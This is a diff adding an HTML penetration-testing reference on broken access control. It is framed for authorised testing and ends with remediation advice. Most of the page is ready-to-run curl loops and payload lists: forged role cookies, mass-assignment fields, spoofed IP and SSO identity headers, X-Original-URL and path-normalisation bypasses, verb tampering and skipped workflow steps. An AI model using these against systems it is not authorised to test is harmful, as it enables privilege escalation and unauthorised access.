@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Access control — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Access <span>control</span></div>
+  <span class="tag">Broken access control reference · by what the server answers</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Access control — Reference</h1>
+    <div class="sub">Signing in says who you are. This is about what you are then allowed to do</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing <strong>access control</strong>: who may open which page and press which button. It is organised by what the server answers when it says no. Use only on systems you are authorized to test. Horizontal problems (another user's records) have their own reference: IDOR.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. List every route: the menu, robots.txt, the JavaScript, comments, the sitemap, a wordlist.</span><span class="ln">2. Ask for each one three times: signed out, as yourself, as a second user (and as an admin if</span><span class="ln">   you were given one). Compare status, size and content, not what the menu shows.</span><span class="ln">3. Whatever answers 401, 403 or a redirect: ask again, differently. Who refused, and what did</span><span class="ln">   it look at?</span><span class="ln">4. Whatever you cannot open: can a field, a cookie or a header of yours change who you are?</span></code></pre>
+<pre><code><span class="ln">B='http://TARGET'; X=(-b 'session=COOKIE')</span><span class="ln">for r in /admin /admin/users /api/users /payroll /export; do</span><span class="ln">  printf '%-16s nobody %s   me %s\n' "$r" \</span><span class="ln">    "$(curl -s -o /dev/null -w '%{http_code}/%{size_download}' "$B$r")" \</span><span class="ln">    "$(curl -s -o /dev/null -w '%{http_code}/%{size_download}' "${X[@]}" "$B$r")"</span><span class="ln">done</span></code></pre>
+<h1 id="what-the-answer-means">What the answer means</h1>
+<table>
+<thead><tr><th>Answer</th><th>It means</th><th>Next</th></tr></thead>
+<tbody>
+<tr><td><strong>200</strong> on a page that is not on your menu</td><td>Nothing checks it</td><td>Done. Is it the same without a session?</td></tr>
+<tr><td><strong>302</strong> to the login page with a body of thousands of bytes</td><td>The page came with the redirect</td><td>Read the body</td></tr>
+<tr><td><strong>401</strong> with <code>WWW-Authenticate</code></td><td>The web server asks, not the application</td><td>Other verbs, the file instead of the folder</td></tr>
+<tr><td><strong>403</strong> with the plain page of a proxy or web server</td><td>Something in front refused, by path or by address</td><td>Another path, another header</td></tr>
+<tr><td><strong>403</strong> with the look of the site</td><td>The application refused: it knows who you are</td><td>Change who you are: cookie, field, header, another step</td></tr>
+<tr><td><strong>404</strong> for a route the JavaScript names</td><td>It exists and wants something else</td><td>Another verb, <code>Accept</code>, <code>X-Requested-With</code></td></tr>
+<tr><td><strong>405</strong></td><td>It exists, and the verb is another</td><td><code>POST</code>, <code>PUT</code>, <code>PATCH</code>, <code>DELETE</code></td></tr>
+<tr><td><strong>200</strong> with "not allowed" in it</td><td>The browser decides</td><td>Read the whole answer</td></tr>
+</tbody>
+</table>
+<h1 id="finding-what-is-not-on-your-menu">Finding what is not on your menu</h1>
+<h2 id="unlinked">Pages nobody links to</h2>
+<pre><code><span class="ln">curl -s "$B/robots.txt"; curl -s "$B/sitemap.xml"</span><span class="ln">curl -s "${X[@]}" "$B/" | grep -oE '(href|src|action)="[^"]+"' | sort -u</span><span class="ln">curl -s "$B/assets/app.js" | grep -oE "['\"]/[A-Za-z0-9_./-]+['\"]" | sort -u</span><span class="ln">ffuf -u "$B/FUZZ" -b 'session=COOKIE' -w raft-medium-words-lowercase.txt -mc all -fc 404</span></code></pre>
+<p>Single-page applications and role-based menus ship the whole list of routes to every browser. Fuzz below a forbidden folder too: a 403 on <code>/admin</code> says nothing about <code>/admin/export</code>.</p>
+<pre><code><span class="ln">/admin /administrator /dashboard /manage /console /internal /backstage /staff /backoffice</span><span class="ln">/api/admin /api/users /api/v1/users /debug /actuator /swagger.json /openapi.json /backup /old</span></code></pre>
+<h2 id="it-redirects-but-the-page-is-there">It redirects, but the page is there</h2>
+<p>In PHP, <code>header('Location: /login')</code> without <code>exit</code> sends the redirect <strong>and goes on to print the page</strong>. Browsers follow and never show it. <code>curl</code> does not follow unless told to.</p>
+<pre><code><span class="ln">curl -si "$B/payroll" | head -20</span><span class="ln">curl -s "$B/payroll" | grep -oiE '&lt;form[^&gt;]*&gt;|&lt;input[^&gt;]*&gt;'      # forms to send without a session</span></code></pre>
+<p>In Burp: *Proxy settings, Match and replace*, response header <code>302 Found</code> to <code>200 OK</code>, to browse the panel as if it were open. The same happens with a JavaScript redirect: the HTML is under it.</p>
+<h1 id="changing-who-you-are">Changing who you are</h1>
+<h2 id="the-role-travels-with-you">The role travels with you</h2>
+<p>Anything the server gave you and then believes when you bring it back.</p>
+<table>
+<thead><tr><th>You see</th><th>Send</th></tr></thead>
+<tbody>
+<tr><td><code>role=user</code>, <code>admin=0</code>, <code>isAdmin=false</code> in a cookie</td><td><code>role=admin</code>, <code>admin=1</code>, <code>isAdmin=true</code></td></tr>
+<tr><td><code>eyJ1Ijoi...</code> with no dots: base64</td><td>Decode, change, encode</td></tr>
+<tr><td><code>eyJ...eyJ...sig</code></td><td>A JWT: see that reference</td></tr>
+<tr><td>32 hex characters that never change</td><td><code>md5</code> of the user or the role</td></tr>
+<tr><td><code>"admin": false</code> in a JSON answer</td><td>The same field in the next request you send</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">for v in admin administrator manager root staff 1 true; do</span><span class="ln">  printf '%-14s %s\n' "$v" "$(curl -s -o /dev/null -w '%{http_code} %{size_download}' -b "session=COOKIE; role=$v" "$B/admin")"</span><span class="ln">done</span></code></pre>
+<p>Also try it in the query string (<code>?admin=true</code>, <code>?debug=1</code>, <code>?role=admin</code>).</p>
+<h2 id="one-field-too-many">One field too many</h2>
+<p>Mass assignment: the server copies every field of the request onto the record.</p>
+<pre><code><span class="ln">1. Find the full record: GET /api/me, the profile page, the answer to a save.</span><span class="ln">2. Send the save again with one extra field from that record.</span><span class="ln">3. Read the record back. Did it stick?</span></code></pre>
+<pre><code><span class="ln">curl -s "${X[@]}" -X PATCH "$B/api/me" -H 'Content-Type: application/json' -d '{"phone":"1","clearance":3}'</span><span class="ln">curl -s "${X[@]}" "$B/profile" -d 'action=update&amp;phone=1&amp;is_admin=true'</span></code></pre>
+<pre><code><span class="ln">is_admin=true  admin=1  role=admin  roles[]=admin  role_id=1  group=staff  level=9  clearance=9</span><span class="ln">verified=true  email_verified=1  active=1  approved=1  balance=99999  plan=enterprise  owner_id=1</span></code></pre>
+<p>Registration forms are the best place: an admin from the first request. If nothing seems to change, sign out and in again. A deny list ("everything except id and role") always misses one.</p>
+<h2 id="the-lock-is-only-in-the-browser">The lock is only in the browser</h2>
+<p>Disabled buttons, read-only and hidden fields, <code>maxlength</code>, a script that says no.</p>
+<pre><code><span class="ln">document.querySelectorAll('[disabled],[readonly],[hidden]').forEach(e =&gt; { e.disabled = false; e.readOnly = false; e.hidden = false; })</span></code></pre>
+<p>A <code>disabled</code> field is not sent at all, so add it by hand in the proxy. What matters is what the server does with the request, so send the request.</p>
+<h1 id="asking-differently">Asking differently</h1>
+<h2 id="another-verb">Another verb</h2>
+<pre><code><span class="ln">for m in GET POST PUT PATCH DELETE OPTIONS FOO; do</span><span class="ln">  printf '%-8s %s\n' $m "$(curl -s -o /dev/null -w '%{http_code} %{size_download}' "${X[@]}" -X $m "$B/admin/thing")"</span><span class="ln">done</span><span class="ln">curl -sI "${X[@]}" "$B/admin/thing"        # HEAD</span></code></pre>
+<table>
+<thead><tr><th>The rule</th><th>What gets past</th></tr></thead>
+<tbody>
+<tr><td>The check is on the POST of the form</td><td>The same data by GET, in the query string</td></tr>
+<tr><td>Apache <code>&lt;Limit GET POST&gt;</code></td><td><code>PUT</code>, <code>PATCH</code>, <code>OPTIONS</code>, any invented verb (not <code>HEAD</code>: it counts as GET)</td></tr>
+<tr><td>Spring <code>antMatchers(HttpMethod.GET, ...)</code></td><td><code>POST</code>, <code>PUT</code>, <code>HEAD</code></td></tr>
+<tr><td>The proxy blocks <code>PUT</code> and <code>DELETE</code></td><td><code>POST</code> with <code>X-HTTP-Method-Override: DELETE</code>, or <code>_method=DELETE</code></td></tr>
+</tbody>
+</table>
+<h2 id="where-you-come-from">Where you come from</h2>
+<p>"Internal network only" is decided from an address, and behind a proxy the address is a header.</p>
+<pre><code><span class="ln">for h in X-Forwarded-For X-Real-IP Client-IP X-Client-IP True-Client-IP X-Originating-IP X-Remote-Addr Forwarded; do</span><span class="ln">  printf '%-10s %s\n' "$(curl -s -o /dev/null -w '%{http_code}' "${X[@]}" -H "$h: 127.0.0.1" "$B/admin")" "$h"</span><span class="ln">done</span></code></pre>
+<p>Values: <code>127.0.0.1</code>, <code>localhost</code>, <code>::1</code>, the server's own address, the network named in the error or in a comment (<code>10.13.0.7</code>), a list (<code>10.13.0.7, 8.8.8.8</code>), and <code>Forwarded: for=127.0.0.1</code>. Applications differ on which end of a list they read.</p>
+<h2 id="the-proxy-sees-one-path-the-application-another">The proxy sees one path, the application another</h2>
+<p>A rule in a proxy judges the request line. If the application routes on something else, the two disagree.</p>
+<pre><code><span class="ln">curl -s "${X[@]}" -H 'X-Original-URL: /admin/users' "$B/"</span><span class="ln">curl -s "${X[@]}" -H 'X-Rewrite-URL: /admin/users' "$B/"</span></code></pre>
+<p>A <code>Vary: X-Original-URL</code> response header gives it away. Parameters stay in the real URL: <code>/?id=7</code> with <code>X-Original-URL: /admin/delete</code>. Other ways of writing the same place, depending on what sits behind the proxy:</p>
+<pre><code><span class="ln">/admin/   /admin/.   //admin   /./admin   /%61dmin   /ADMIN   /admin;x   /admin..;/   /x/..;/admin</span><span class="ln">/admin%20   /admin%09   /admin.json   /admin/index.php   /admin%3fx.php</span></code></pre>
+<p>Send them with <code>curl --path-as-is</code>, or curl tidies the path before it leaves.</p>
+<h2 id="a-header-only-the-proxy-may-set">A header only the proxy may set</h2>
+<p>Single sign-on in front of an application usually ends in a header: <code>X-Forwarded-User</code>, <code>X-Remote-User</code>, <code>Remote-User</code>, <code>X-WEBAUTH-USER</code>. The application believes it. The proxy must remove whatever the client sent under that name, and "that name" is where it goes wrong.</p>
+<pre><code><span class="ln">for h in X-Forwarded-User X-Remote-User Remote-User X-User X-Authenticated-User X-WEBAUTH-USER; do</span><span class="ln">  printf '%-10s %s\n' "$(curl -s -o /dev/null -w '%{http_code}' -H "$h: admin" "$B/office")" "$h"</span><span class="ln">done</span><span class="ln">curl -s -H 'X_Forwarded_User: admin' "$B/office"       # underscores</span><span class="ln">curl -s -H 'X-Forwarded_User: admin' "$B/office"       # one of each</span></code></pre>
+<p>CGI, WSGI and PHP's <code>$_SERVER</code> turn header names into variables: capitals, dashes into underscores. <code>X-Forwarded-User</code> and <code>X_Forwarded_User</code> become the same <code>HTTP_X_FORWARDED_USER</code>, and a proxy that strips only the first lets the second through. You also need a valid name: look for a user list first.</p>
+<h1 id="checked-only-in-part">Checked only in part</h1>
+<h2 id="checked-halfway">Only the first step</h2>
+<p>A wizard checks the role on screen one and trusts that nobody reaches screen three any other way.</p>
+<pre><code><span class="ln">curl -s "${X[@]}" "$B/admin/role" -d 'username=me&amp;role=admin'</span><span class="ln">curl -s "${X[@]}" "$B/admin/role/done" -d 'username=me&amp;role=admin&amp;confirmed=1'</span></code></pre>
+<p>The address and the fields of the last step are in the JavaScript, in the form of step two if you can see it, or guessable: <code>confirm=1</code>, <code>confirmed=true</code>, <code>step=3</code>, <code>action=save</code>.</p>
+<table>
+<thead><tr><th>They check</th><th>Send</th></tr></thead>
+<tbody>
+<tr><td><code>Referer</code></td><td><code>-H 'Referer: http://TARGET/admin/role/confirm'</code></td></tr>
+<tr><td><code>X-Requested-With</code></td><td><code>-H 'X-Requested-With: XMLHttpRequest'</code></td></tr>
+<tr><td>The form, not the JSON</td><td>The same data as <code>application/json</code>, and the other way round</td></tr>
+<tr><td>At sign-in, not after</td><td>A session opened before the role was taken away</td></tr>
+</tbody>
+</table>
+<h2 id="another-door">Another door</h2>
+<pre><code><span class="ln">for v in v0 v1 v2 v3 beta internal mobile old; do</span><span class="ln">  printf '%-10s %s\n' $v "$(curl -s -o /dev/null -w '%{http_code} %{size_download}' "${X[@]}" "$B/api/$v/users")"</span><span class="ln">done</span></code></pre>
+<p>The old version of an API usually missed the check that the new one got, and often returns more fields. Also: <code>/users.json</code>, <code>?format=json</code>, <code>/export</code>, GraphQL, WebSockets, another host name (<code>dev.</code>, <code>staging.</code>), another port with no proxy in front.</p>
+<h1 id="reporting-it">Reporting it</h1>
+<ul>
+<li>Give the permission matrix: for each route, what each role should get and what it got.</li>
+<li>Show the request that proves it, as the lower role, with the status and the first lines of</li>
+</ul>
+<p>the answer.</p>
+<ul>
+<li>The fix: deny by default, one check on the server for every route and every verb, made from</li>
+</ul>
+<p>the session and nothing the client sends. Proxies do not authorise, they route.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
